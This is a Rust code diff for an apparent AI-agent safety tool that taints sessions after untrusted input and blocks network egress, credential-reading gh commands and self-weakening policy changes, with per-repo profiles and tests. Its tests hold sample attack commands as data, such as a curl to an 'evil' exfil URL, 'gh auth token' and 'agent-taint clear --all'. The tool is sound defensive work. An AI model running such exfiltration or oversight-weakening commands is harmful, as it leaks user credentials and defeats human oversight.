@@ -1,3 +1,4 @@
+use std::collections::BTreeMap;
 use std::fs;
 use std::path::{Path, PathBuf};
 
@@ -55,6 +56,28 @@ impl Decision {
     }
 }
 
+#[derive(Debug, Clone, Default, Serialize, Deserialize)]
+pub struct RepoProfile {
+    /// Start sessions inside this repo as tainted automatically
+    #[serde(default)]
+    pub untrusted: bool,
+    /// Override strict_shell when working inside this repo
+    #[serde(default)]
+    pub strict_shell: Option<bool>,
+    /// Deny all network egress when tainted (clears global allowed_hosts and allowed_gh_api_prefixes)
+    #[serde(default)]
+    pub deny_network: bool,
+    /// Additional destination hosts allowed only inside this repo
+    #[serde(default)]
+    pub allowed_hosts: Vec<String>,
+    /// Additional read-only `gh api` prefixes allowed only inside this repo
+    #[serde(default)]
+    pub allowed_gh_api_prefixes: Vec<String>,
+    /// Additional trusted MCP server prefixes allowed only inside this repo
+    #[serde(default)]
+    pub trusted_mcp_prefixes: Vec<String>,
+}
+
 #[derive(Debug, Clone, Serialize, Deserialize)]
 pub struct Policy {
     /// Audit/learn mode: log would-be blocks to audit.jsonl without blocking execution
@@ -72,12 +95,18 @@ pub struct Policy {
     /// Repositories always treated as untrusted (any session working inside them starts tainted)
     #[serde(default)]
     pub untrusted_repos: Vec<String>,
+    /// Per-repository capability profiles keyed by canonical repo path (longest prefix match wins)
+    #[serde(default)]
+    pub repo_profiles: BTreeMap<String, RepoProfile>,
     /// Trusted local MCP server names/prefixes that will NOT taint a session (e.g. "plur", "mcp__plur__")
     #[serde(default)]
     pub trusted_mcp_prefixes: Vec<String>,
     /// Destination hosts/IPs allowed for ssh/scp/rsync/curl/wget even in a tainted session
     #[serde(default = "default_allowed_hosts")]
     pub allowed_hosts: Vec<String>,
+    /// Read-only `gh api` endpoint prefixes allowed in a tainted session (e.g. "repos/ethersphere/", "orgs/ethersphere/")
+    #[serde(default)]
+    pub allowed_gh_api_prefixes: Vec<String>,
     /// Additional tool name substrings that taint a session
     #[serde(default)]
     pub extra_taint_tools: Vec<String>,
@@ -109,12 +138,73 @@ impl Default for Policy {
             strict_shell: false,
             ask_on_git_push: true,
             untrusted_repos: Vec::new(),
+            repo_profiles: BTreeMap::new(),
             trusted_mcp_prefixes: Vec::new(),
             allowed_hosts: default_allowed_hosts(),
+            allowed_gh_api_prefixes: Vec::new(),
             extra_taint_tools: Vec::new(),
             extra_credential_paths: Vec::new(),
             extra_untrusted_paths: Vec::new(),
         }
+    }
+}
+
+impl Policy {
+    /// Resolve the effective policy for a given working directory by applying the longest
+    /// matching entry from `repo_profiles` (if any). Profiles live only in user policy.json,
+    /// never inside the repo itself.
+    pub fn effective_for_cwd(&self, cwd: Option<&str>) -> std::borrow::Cow<'_, Policy> {
+        let Some(cwd) = cwd else {
+            return std::borrow::Cow::Borrowed(self);
+        };
+        let matched = self
+            .repo_profiles
+            .iter()
+            .filter(|(repo, _)| {
+                !repo.is_empty() && (cwd == repo.as_str() || cwd.starts_with(&format!("{repo}/")))
+            })
+            .max_by_key(|(repo, _)| repo.len());
+
+        let Some((repo, profile)) = matched else {
+            return std::borrow::Cow::Borrowed(self);
+        };
+
+        let mut eff = self.clone();
+        if profile.untrusted && !eff.untrusted_repos.contains(repo) {
+            eff.untrusted_repos.push(repo.clone());
+        }
+        if let Some(strict) = profile.strict_shell {
+            eff.strict_shell = strict;
+        }
+        if profile.deny_network {
+            eff.allowed_hosts.clear();
+            eff.allowed_gh_api_prefixes.clear();
+        } else {
+            for h in &profile.allowed_hosts {
+                if !eff.allowed_hosts.iter().any(|x| x.eq_ignore_ascii_case(h)) {
+                    eff.allowed_hosts.push(h.clone());
+                }
+            }
+            for p in &profile.allowed_gh_api_prefixes {
+                if !eff
+                    .allowed_gh_api_prefixes
+                    .iter()
+                    .any(|x| x.eq_ignore_ascii_case(p))
+                {
+                    eff.allowed_gh_api_prefixes.push(p.clone());
+                }
+            }
+        }
+        for m in &profile.trusted_mcp_prefixes {
+            if !eff
+                .trusted_mcp_prefixes
+                .iter()
+                .any(|x| x.eq_ignore_ascii_case(m))
+            {
+                eff.trusted_mcp_prefixes.push(m.clone());
+            }
+        }
+        std::borrow::Cow::Owned(eff)
     }
 }
 
@@ -426,7 +516,9 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
     if lower.contains("git pull")
         || lower.contains("git fetch")
         || lower.contains("gh issue view")
+        || lower.contains("gh issue list")
         || lower.contains("gh pr view")
+        || lower.contains("gh pr list")
         || lower.contains("gh pr diff")
         || lower.contains("gh api")
     {
@@ -435,8 +527,271 @@ fn shell_fetches_untrusted(cmd: &str) -> Option<&'static str> {
     None
 }
 
+/// Split a shell command into pipeline/list segments (`;`, `&&`, `||`, `|`, `\n`),
+/// respecting single and double quotes so quoted pipes (e.g. `gh api ... --jq '.[] | .name'`)
+/// stay in the same segment.
+fn split_shell_segments(cmd: &str) -> Vec<Vec<String>> {
+    let mut segments: Vec<Vec<String>> = Vec::new();
+    let mut current_seg: Vec<String> = Vec::new();
+    let mut current_tok = String::new();
+    let mut quote: Option<char> = None;
+    let mut chars = cmd.chars().peekable();
+
+    let flush_tok = |seg: &mut Vec<String>, tok: &mut String| {
+        if !tok.is_empty() {
+            seg.push(std::mem::take(tok));
+        }
+    };
+    let flush_seg = |segs: &mut Vec<Vec<String>>, seg: &mut Vec<String>, tok: &mut String| {
+        flush_tok(seg, tok);
+        if !seg.is_empty() {
+            segs.push(std::mem::take(seg));
+        }
+    };
+
+    while let Some(c) = chars.next() {
+        if let Some(q) = quote {
+            if c == '\\' && q == '"' {
+                if let Some(next) = chars.next() {
+                    current_tok.push(next);
+                }
+            } else if c == q {
+                quote = None;
+            } else {
+                current_tok.push(c);
+            }
+            continue;
+        }
+        match c {
+            '\'' | '"' => quote = Some(c),
+            '\\' => {
+                if let Some(next) = chars.next() {
+                    current_tok.push(next);
+                }
+            }
+            ';' | '\n' => flush_seg(&mut segments, &mut current_seg, &mut current_tok),
+            '|' | '&' => {
+                if chars.peek() == Some(&c) {
+                    chars.next();
+                }
+                flush_seg(&mut segments, &mut current_seg, &mut current_tok);
+            }
+            w if w.is_whitespace() => flush_tok(&mut current_seg, &mut current_tok),
+            _ => current_tok.push(c),
+        }
+    }
+    flush_seg(&mut segments, &mut current_seg, &mut current_tok);
+    segments
+}
+
+/// Extract the tokens after `gh` for every `gh` invocation in a shell command.
+fn extract_gh_invocations(cmd: &str) -> Vec<Vec<String>> {
+    let mut out = Vec::new();
+    for seg in split_shell_segments(cmd) {
+        let mut idx = 0;
+        // Skip leading env assignments (FOO=bar) and wrappers like `command`
+        while idx < seg.len() {
+            let t = &seg[idx];
+            if t.contains('=') && !t.starts_with('-') {
+                idx += 1;
+                continue;
+            }
+            if t == "command" {
+                idx += 1;
+                continue;
+            }
+            break;
+        }
+        if idx < seg.len() {
+            let base = Path::new(&seg[idx])
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or(&seg[idx]);
+            if base.eq_ignore_ascii_case("gh") {
+                out.push(seg[idx + 1..].to_vec());
+            }
+        }
+    }
+    out
+}
+
+fn normalize_gh_api_endpoint(raw: &str) -> String {
+    let trimmed = raw.trim();
+    let no_host = trimmed
+        .strip_prefix("https://api.github.com/")
+        .or_else(|| trimmed.strip_prefix("http://api.github.com/"))
+        .unwrap_or(trimmed);
+    no_host.trim_start_matches('/').to_ascii_lowercase()
+}
+
+fn suggest_gh_api_prefix(endpoint: &str) -> String {
+    let parts: Vec<&str> = endpoint.split('/').filter(|s| !s.is_empty()).collect();
+    if parts.len() >= 2 && matches!(parts[0], "repos" | "orgs" | "users") {
+        format!("{}/{}/", parts[0], parts[1])
+    } else if !parts.is_empty() {
+        format!("{}/", parts[0])
+    } else {
+        endpoint.to_string()
+    }
+}
+
+fn evaluate_gh_api_args(args: &[String], policy: &Policy) -> Option<String> {
+    let mut mutating = false;
+    let mut endpoint: Option<String> = None;
+    let mut i = 0;
+
+    while i < args.len() {
+        let a = args[i].as_str();
+        if a == "--" {
+            if let Some(next) = args.get(i + 1)
+                && endpoint.is_none()
+            {
+                endpoint = Some(next.clone());
+            }
+            break;
+        }
+        if a == "-X" || a == "--method" {
+            let method = args.get(i + 1).map(|s| s.as_str()).unwrap_or("");
+            if !method.eq_ignore_ascii_case("get") {
+                mutating = true;
+            }
+            i += 2;
+            continue;
+        }
+        if let Some(method) = a.strip_prefix("--method=") {
+            if !method.eq_ignore_ascii_case("get") {
+                mutating = true;
+            }
+            i += 1;
+            continue;
+        }
+        if a.starts_with("-X") && a.len() > 2 {
+            let method = &a[2..];
+            if !method.eq_ignore_ascii_case("get") {
+                mutating = true;
+            }
+            i += 1;
+            continue;
+        }
+        if matches!(a, "-f" | "-F" | "--field" | "--raw-field" | "--input")
+            || a.starts_with("-f")
+            || a.starts_with("-F")
+            || a.starts_with("--field=")
+            || a.starts_with("--raw-field=")
+            || a.starts_with("--input=")
+        {
+            mutating = true;
+            if matches!(a, "-f" | "-F" | "--field" | "--raw-field" | "--input") {
+                i += 2;
+            } else {
+                i += 1;
+            }
+            continue;
+        }
+        // Flags that consume a following argument
+        if matches!(
+            a,
+            "-H" | "--header"
+                | "-q"
+                | "--jq"
+                | "-t"
+                | "--template"
+                | "--hostname"
+                | "--cache"
+                | "-p"
+                | "--preview"
+        ) {
+            i += 2;
+            continue;
+        }
+        if a.starts_with('-') {
+            i += 1;
+            continue;
+        }
+        if endpoint.is_none() {
+            endpoint = Some(a.to_string());
+        }
+        i += 1;
+    }
+
+    if mutating {
+        return Some("mutating `gh api` command blocked in tainted session".to_string());
+    }
+
+    let Some(raw_ep) = endpoint else {
+        return Some("outbound `gh api` command blocked in tainted session".to_string());
+    };
+    let ep = normalize_gh_api_endpoint(&raw_ep);
+    if ep.is_empty()
+        || ep == "graphql"
+        || ep.contains("..")
+        || ep.contains('$')
+        || ep.contains('`')
+    {
+        return Some("outbound `gh api` command blocked in tainted session".to_string());
+    }
+
+    let allowed = policy.allowed_gh_api_prefixes.iter().any(|raw_pat| {
+        let pat = normalize_gh_api_endpoint(raw_pat);
+        !pat.is_empty() && ep.starts_with(&pat)
+    });
+    if allowed {
+        return None;
+    }
+
+    let suggested = suggest_gh_api_prefix(&ep);
+    Some(format!(
+        "outbound `gh api` to `{ep}` blocked in tainted session (to allow read-only GETs, run `agent-taint allow-gh-api add {suggested}`)"
+    ))
+}
+
+fn shell_has_gh_deny(cmd: &str, policy: &Policy) -> Option<String> {
+    for args in extract_gh_invocations(cmd) {
+        let sub = args.first().map(|s| s.to_ascii_lowercase());
+        let sub2 = args.get(1).map(|s| s.to_ascii_lowercase());
+        match (sub.as_deref(), sub2.as_deref()) {
+            (Some("api"), _) => {
+                if let Some(why) = evaluate_gh_api_args(&args[1..], policy) {
+                    return Some(why);
+                }
+            }
+            (Some("secret"), _) => {
+                return Some("`gh secret` management blocked in tainted session".to_string());
+            }
+            (Some("ssh-key") | Some("gpg-key"), _) => {
+                return Some("`gh` key management blocked in tainted session".to_string());
+            }
+            (Some("auth"), Some("status")) => {}
+            (Some("auth"), _) => {
+                return Some("privileged `gh auth` command blocked in tainted session".to_string());
+            }
+            (Some("variable"), Some("set" | "delete")) => {
+                return Some("`gh variable` mutation blocked in tainted session".to_string());
+            }
+            (Some("repo"), Some("delete" | "archive" | "rename" | "create" | "edit" | "deploy-key")) => {
+                return Some("privileged `gh repo` mutation blocked in tainted session".to_string());
+            }
+            (Some("release"), Some("create" | "delete" | "edit" | "upload")) => {
+                return Some("`gh release` mutation blocked in tainted session".to_string());
+            }
+            (Some("workflow"), Some("run" | "disable" | "enable")) => {
+                return Some("`gh workflow` mutation blocked in tainted session".to_string());
+            }
+            _ => {}
+        }
+    }
+    None
+}
+
 fn shell_reads_credentials(cmd: &str, policy: &Policy) -> Option<&'static str> {
     let lower = cmd.to_ascii_lowercase();
+    for args in extract_gh_invocations(cmd) {
+        if args.first().is_some_and(|s| s.eq_ignore_ascii_case("auth"))
+            && args.get(1).is_some_and(|s| s.eq_ignore_ascii_case("token"))
+        {
+            return Some("`gh auth token` exposes GitHub credentials");
+        }
+    }
     let tokens = tokenize_shell(cmd);
     for tok in &tokens {
         let base = Path::new(tok)
@@ -490,16 +845,47 @@ fn shell_has_obfuscated_exec(cmd: &str) -> Option<&'static str> {
 
 fn shell_is_git_or_gh_publish(cmd: &str) -> Option<&'static str> {
     let lower = cmd.to_ascii_lowercase();
-    if lower.contains("git push")
-        || lower.contains("gh pr comment")
-        || lower.contains("gh issue comment")
-        || lower.contains("gh pr create")
-        || lower.contains("gh issue create")
-        || lower.contains("gh gist")
-    {
+    if lower.contains("git push") {
         return Some("outbound git/GitHub write requires confirmation in tainted session");
     }
+    for args in extract_gh_invocations(cmd) {
+        let sub = args.first().map(|s| s.to_ascii_lowercase());
+        let sub2 = args.get(1).map(|s| s.to_ascii_lowercase());
+        match (sub.as_deref(), sub2.as_deref()) {
+            (
+                Some("pr"),
+                Some("comment" | "create" | "review" | "merge" | "edit" | "close" | "reopen" | "ready"),
+            )
+            | (Some("issue"), Some("comment" | "create" | "edit" | "close" | "reopen")) => {
+                return Some("outbound git/GitHub write requires confirmation in tainted session");
+            }
+            (Some("gist"), Some("view" | "list")) => {}
+            (Some("gist"), _) => {
+                return Some("outbound git/GitHub write requires confirmation in tainted session");
+            }
+            _ => {}
+        }
+    }
     None
+}
+
+pub(crate) fn is_valid_host(host: &str) -> bool {
+    if host.is_empty() || host.len() > 253 {
+        return false;
+    }
+    if host.starts_with('-') || host.starts_with('.') || host.ends_with('.') {
+        return false;
+    }
+    if !host.chars().any(|c| c.is_ascii_alphanumeric()) {
+        return false;
+    }
+    // IPv6 literal (e.g. ::1, fe80::1)
+    if host.contains(':') {
+        return host.chars().all(|c| c.is_ascii_hexdigit() || c == ':');
+    }
+    // Hostname, IPv4, or SSH config Host alias
+    host.chars()
+        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_'))
 }
 
 fn extract_url_host(tok: &str) -> Option<String> {
@@ -600,7 +986,13 @@ fn extract_egress_hosts(cmd: &str, tool: &str) -> Vec<String> {
             }
             if let Some((left, _)) = tok.split_once(':') {
                 let host = left.rsplit('@').next().unwrap_or(left).to_ascii_lowercase();
-                if !host.is_empty() && !host.contains('/') && !hosts.contains(&host) {
+                if !host.is_empty()
+                    && !host.contains('/')
+                    && !host.contains('=')
+                    && !host.contains('"')
+                    && !host.contains('\'')
+                    && !hosts.contains(&host)
+                {
                     hosts.push(host);
                 }
             }
@@ -611,6 +1003,9 @@ fn extract_egress_hosts(cmd: &str, tool: &str) -> Vec<String> {
 }
 
 fn host_is_allowed(host: &str, policy: &Policy) -> bool {
+    if !is_valid_host(host) {
+        return false;
+    }
     let h = host.to_ascii_lowercase();
     policy
         .allowed_hosts
@@ -660,7 +1055,8 @@ fn shell_has_network_egress(cmd: &str, policy: &Policy) -> Option<(String, Optio
             }
             let blocked_host = targets
                 .into_iter()
-                .find(|h| !host_is_allowed(h, policy));
+                .find(|h| !host_is_allowed(h, policy))
+                .filter(|h| is_valid_host(h));
             let msg = match &blocked_host {
                 Some(h) => format!(
                     "network egress (`{base}`) to untrusted host `{h}` blocked in tainted session (if trusted, run `agent-taint allow-host add {h}`)"
@@ -670,10 +1066,10 @@ fn shell_has_network_egress(cmd: &str, policy: &Policy) -> Option<(String, Optio
             return Some((msg, blocked_host));
         }
     }
-    if lower.contains("gh api")
-        || lower.contains("cargo publish")
-        || lower.contains("npm publish")
-    {
+    if let Some(why) = shell_has_gh_deny(cmd, policy) {
+        return Some((why, None));
+    }
+    if lower.contains("cargo publish") || lower.contains("npm publish") {
         return Some((
             "outbound publish/API command blocked in tainted session".to_string(),
             None,
@@ -714,8 +1110,80 @@ fn shell_modifies_persistence(cmd: &str) -> Option<&'static str> {
     None
 }
 
+fn shell_weakens_agent_taint(cmd: &str) -> Option<&'static str> {
+    for seg in split_shell_segments(cmd) {
+        let mut idx = 0;
+        while idx < seg.len() {
+            let t = &seg[idx];
+            if (t.contains('=') && !t.starts_with('-')) || t == "command" {
+                idx += 1;
+                continue;
+            }
+            break;
+        }
+        if idx >= seg.len() {
+            continue;
+        }
+        let base = Path::new(&seg[idx])
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(&seg[idx]);
+        if !base.eq_ignore_ascii_case("agent-taint") {
+            continue;
+        }
+        let args = &seg[idx + 1..];
+        let mut i = 0;
+        // Skip global flags like --state-dir <dir> or --policy <path>
+        while i < args.len() {
+            let a = args[i].as_str();
+            if matches!(a, "--state-dir" | "--policy") {
+                i += 2;
+                continue;
+            }
+            if a.starts_with("--state-dir=") || a.starts_with("--policy=") {
+                i += 1;
+                continue;
+            }
+            break;
+        }
+        let sub = args.get(i).map(|s| s.to_ascii_lowercase());
+        let sub2 = args.get(i + 1).map(|s| s.to_ascii_lowercase());
+        match (sub.as_deref(), sub2.as_deref()) {
+            (Some("clear"), _) => {
+                return Some("clearing session taint requires confirmation");
+            }
+            (Some("mode"), _) => {
+                return Some("changing agent-taint mode requires confirmation");
+            }
+            (Some("allow-host" | "trusted-mcp" | "allow-gh-api"), Some("add")) => {
+                return Some("expanding agent-taint allowlist requires confirmation");
+            }
+            (Some("repo-profile"), Some("set" | "remove")) => {
+                return Some("modifying agent-taint repo profile requires confirmation");
+            }
+            (Some("untrusted-repo"), Some("remove")) => {
+                return Some("removing untrusted repo requires confirmation");
+            }
+            (Some("discover"), _)
+                if args
+                    .iter()
+                    .any(|a| a == "--apply-local-mcp" || a == "--apply-ssh") =>
+            {
+                return Some("applying discovered allowlists requires confirmation");
+            }
+            (Some("init-policy" | "install"), _) => {
+                return Some("modifying agent-taint configuration requires confirmation");
+            }
+            _ => {}
+        }
+    }
+    None
+}
+
 /// Evaluate whether a completed tool call introduced untrusted content (taint source).
 pub fn classify_taint_source(inv: &ToolInvocation, policy: &Policy) -> Option<String> {
+    let eff = policy.effective_for_cwd(inv.cwd.as_deref());
+    let policy = eff.as_ref();
     let name_lower = inv.tool_name.to_ascii_lowercase();
 
     if is_web_or_browser_tool(&name_lower) {
@@ -770,6 +1238,8 @@ pub fn evaluate_pre_tool(
     inv: &ToolInvocation,
     policy: &Policy,
 ) -> Decision {
+    let eff = policy.effective_for_cwd(inv.cwd.as_deref());
+    let policy = eff.as_ref();
     let name_lower = inv.tool_name.to_ascii_lowercase();
     let untrusted_repo = cwd_is_untrusted_repo(inv.cwd.as_deref(), policy);
     let effectively_tainted = state.tainted || untrusted_repo.is_some();
@@ -894,6 +1364,9 @@ pub fn evaluate_pre_tool(
             }
             if let Some(why) = shell_modifies_persistence(cmd) {
                 return Decision::deny(format!("agent-taint: BLOCKED ({why}){suffix}"));
+            }
+            if let Some(why) = shell_weakens_agent_taint(cmd) {
+                return Decision::ask(format!("agent-taint: {why}{suffix}"));
             }
             if let Some(why) = shell_is_git_or_gh_publish(cmd) {
                 return if policy.ask_on_git_push {
@@ -1157,5 +1630,269 @@ mod tests {
             cwd: None,
         };
         assert_eq!(evaluate_pre_tool(&tainted, &ssh_cred, &policy).verdict, Verdict::Deny);
+    }
+
+    #[test]
+    fn invalid_or_dynamic_hosts_still_block_without_bogus_allow_host_hint() {
+        let policy = Policy::default();
+        let tainted = SessionState {
+            session_id: "s6".into(),
+            tainted: true,
+            taint_events: vec![crate::state::TaintEvent {
+                timestamp_unix: 1,
+                tool: "WebFetch".into(),
+                reason: "web/browser tool `WebFetch`".into(),
+            }],
+            ..Default::default()
+        };
+
+        // Shell variable in URL must still be blocked, but not emitted as a target_host
+        let dyn_curl = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "curl http://${levels}/status"}),
+            cwd: None,
+        };
+        let dec = evaluate_pre_tool(&tainted, &dyn_curl, &policy);
+        assert_eq!(dec.verdict, Verdict::Deny);
+        assert_eq!(dec.target_host, None);
+        assert!(!dec.reason.unwrap().contains("allow-host add"));
+
+        // Allowed URL combined with dynamic URL must still be blocked (no allowlist bypass)
+        let mixed_curl = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "curl http://127.0.0.1/ok && curl http://${evil}/exfil"}),
+            cwd: None,
+        };
+        let dec = evaluate_pre_tool(&tainted, &mixed_curl, &policy);
+        assert_eq!(dec.verdict, Verdict::Deny);
+        assert_eq!(dec.target_host, None);
+
+        // Non-host flag text containing `:` in a command mentioning scp/rsync must not become a host
+        let bogus_scp = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": r#"rsync -a help="gateway:foo" ./a ./b"#}),
+            cwd: None,
+        };
+        let dec = evaluate_pre_tool(&tainted, &bogus_scp, &policy);
+        assert_eq!(dec.verdict, Verdict::Deny);
+        assert_eq!(dec.target_host, None);
+    }
+
+    #[test]
+    fn fine_grained_gh_rules_enforce_allowlist_denies_and_asks() {
+        let mut policy = Policy::default();
+        let tainted = SessionState {
+            session_id: "s7".into(),
+            tainted: true,
+            taint_events: vec![crate::state::TaintEvent {
+                timestamp_unix: 1,
+                tool: "Bash".into(),
+                reason: "shell command retrieves external git/GitHub content".into(),
+            }],
+            ..Default::default()
+        };
+
+        let run = |cmd: &str, pol: &Policy| {
+            evaluate_pre_tool(
+                &tainted,
+                &ToolInvocation {
+                    tool_name: "Bash".into(),
+                    args: json!({"command": cmd}),
+                    cwd: None,
+                },
+                pol,
+            )
+        };
+
+        // 1. Unallowlisted `gh api` GET is DENIED with actionable hint
+        let dec = run("gh api repos/myorg/app/collaborators", &policy);
+        assert_eq!(dec.verdict, Verdict::Deny);
+        assert!(
+            dec.reason
+                .unwrap()
+                .contains("agent-taint allow-gh-api add repos/myorg/")
+        );
+
+        // 2. Allowlisted `gh api` GET (with quoted jq pipe) is ALLOWED
+        policy.allowed_gh_api_prefixes.push("repos/myorg/".into());
+        assert_eq!(
+            run(
+                "gh api repos/myorg/app/collaborators --jq '.[] | .login'",
+                &policy
+            )
+            .verdict,
+            Verdict::Allow
+        );
+
+        // 3. Mutating `gh api` is ALWAYS hard-DENIED even on allowlisted prefix
+        for cmd in [
+            "gh api -X PUT repos/myorg/app/collaborators/alice",
+            "gh api --method=DELETE repos/myorg/app/collaborators/alice",
+            "gh api -XPOST repos/myorg/app/issues",
+            "gh api repos/myorg/app/issues -f title=hi",
+            "gh api repos/myorg/app/issues -F body=@/tmp/x",
+            "gh api repos/myorg/app/issues --input body.json",
+            "gh api repos/myorg/../evil/repo",
+            "gh api repos/myorg/app && gh api repos/other/repo",
+        ] {
+            assert_eq!(run(cmd, &policy).verdict, Verdict::Deny, "expected Deny for: {cmd}");
+        }
+
+        // 4. High-privilege / credential `gh` commands are hard-DENIED
+        for cmd in [
+            "gh auth token",
+            "gh secret set FOO -b bar",
+            "gh ssh-key add ~/.ssh/id_ed25519.pub",
+            "gh gpg-key add key.asc",
+            "gh repo delete myorg/test --yes",
+            "gh workflow run deploy.yml",
+        ] {
+            assert_eq!(run(cmd, &policy).verdict, Verdict::Deny, "expected Deny for: {cmd}");
+        }
+        // `gh auth token` also classifies as secret access in clean sessions
+        assert!(classify_secret_access(
+            &ToolInvocation {
+                tool_name: "Bash".into(),
+                args: json!({"command": "gh auth token"}),
+                cwd: None,
+            },
+            &policy
+        )
+        .is_some());
+
+        // 5. PR/issue writes downgrade to ASK
+        for cmd in [
+            "gh pr comment 42 --body lgtm",
+            "gh pr create --title test",
+            "gh pr review 42 --approve",
+            "gh pr merge 42 --squash",
+            "gh issue comment 10 --body hi",
+        ] {
+            assert_eq!(run(cmd, &policy).verdict, Verdict::Ask, "expected Ask for: {cmd}");
+        }
+
+        // 6. Read-only `gh pr view` / `gh auth status` stay allowed
+        assert_eq!(run("gh pr view 42", &policy).verdict, Verdict::Allow);
+        assert_eq!(run("gh auth status", &policy).verdict, Verdict::Allow);
+    }
+
+    #[test]
+    fn tainted_session_gates_self_weakening_agent_taint_commands() {
+        let policy = Policy::default();
+        let tainted = SessionState {
+            session_id: "s8".into(),
+            tainted: true,
+            taint_events: vec![crate::state::TaintEvent {
+                timestamp_unix: 1,
+                tool: "WebFetch".into(),
+                reason: "web/browser tool `WebFetch`".into(),
+            }],
+            ..Default::default()
+        };
+        let run = |cmd: &str| {
+            evaluate_pre_tool(
+                &tainted,
+                &ToolInvocation {
+                    tool_name: "Bash".into(),
+                    args: json!({"command": cmd}),
+                    cwd: None,
+                },
+                &policy,
+            )
+            .verdict
+        };
+
+        // Policy-weakening commands must require confirmation (Ask)
+        for cmd in [
+            "agent-taint clear s8",
+            "agent-taint clear --all",
+            "agent-taint mode audit",
+            "agent-taint allow-host add evil.example",
+            "agent-taint trusted-mcp add discord",
+            "agent-taint allow-gh-api add repos/myorg/",
+            "agent-taint discover --apply-local-mcp",
+        ] {
+            assert_eq!(run(cmd), Verdict::Ask, "expected Ask for: {cmd}");
+        }
+
+        // Read-only inspection stays allowed (used by /taint-review and /taint-setup)
+        for cmd in [
+            "agent-taint review --json",
+            "agent-taint discover --json",
+            "agent-taint status",
+            "agent-taint allow-host list",
+        ] {
+            assert_eq!(run(cmd), Verdict::Allow, "expected Allow for: {cmd}");
+        }
+    }
+
+    #[test]
+    fn repo_profiles_scope_capabilities_and_lockdown_per_project() {
+        let mut policy = Policy::default();
+        policy.allowed_hosts.push("global.internal".into());
+        policy.repo_profiles.insert(
+            "/work/infra".into(),
+            RepoProfile {
+                allowed_hosts: vec!["198.51.100.10".into()],
+                allowed_gh_api_prefixes: vec!["repos/myorg/".into()],
+                ..Default::default()
+            },
+        );
+        policy.repo_profiles.insert(
+            "/tmp/stranger".into(),
+            RepoProfile {
+                untrusted: true,
+                deny_network: true,
+                strict_shell: Some(true),
+                ..Default::default()
+            },
+        );
+
+        let tainted = SessionState {
+            session_id: "s9".into(),
+            tainted: true,
+            taint_events: vec![crate::state::TaintEvent {
+                timestamp_unix: 1,
+                tool: "WebFetch".into(),
+                reason: "web/browser tool `WebFetch`".into(),
+            }],
+            ..Default::default()
+        };
+
+        // Inside /work/infra: repo-scoped host & gh api GET are allowed
+        let infra_gh = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh api repos/myorg/app"}),
+            cwd: Some("/work/infra/ansible".into()),
+        };
+        assert_eq!(evaluate_pre_tool(&tainted, &infra_gh, &policy).verdict, Verdict::Allow);
+
+        // Outside /work/infra: that same gh api GET is denied
+        let other_gh = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "gh api repos/myorg/app"}),
+            cwd: Some("/work/personal".into()),
+        };
+        assert_eq!(evaluate_pre_tool(&tainted, &other_gh, &policy).verdict, Verdict::Deny);
+
+        // Inside /tmp/stranger (clean session): untrusted + deny_network blocks even global.internal,
+        // and strict_shell forces Ask on plain shell commands
+        let clean = SessionState {
+            session_id: "s10".into(),
+            ..Default::default()
+        };
+        let stranger_curl = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "curl http://global.internal/health"}),
+            cwd: Some("/tmp/stranger/src".into()),
+        };
+        assert_eq!(evaluate_pre_tool(&clean, &stranger_curl, &policy).verdict, Verdict::Deny);
+
+        let stranger_test = ToolInvocation {
+            tool_name: "Bash".into(),
+            args: json!({"command": "cargo test"}),
+            cwd: Some("/tmp/stranger".into()),
+        };
+        assert_eq!(evaluate_pre_tool(&clean, &stranger_test, &policy).verdict, Verdict::Ask);
     }
 }
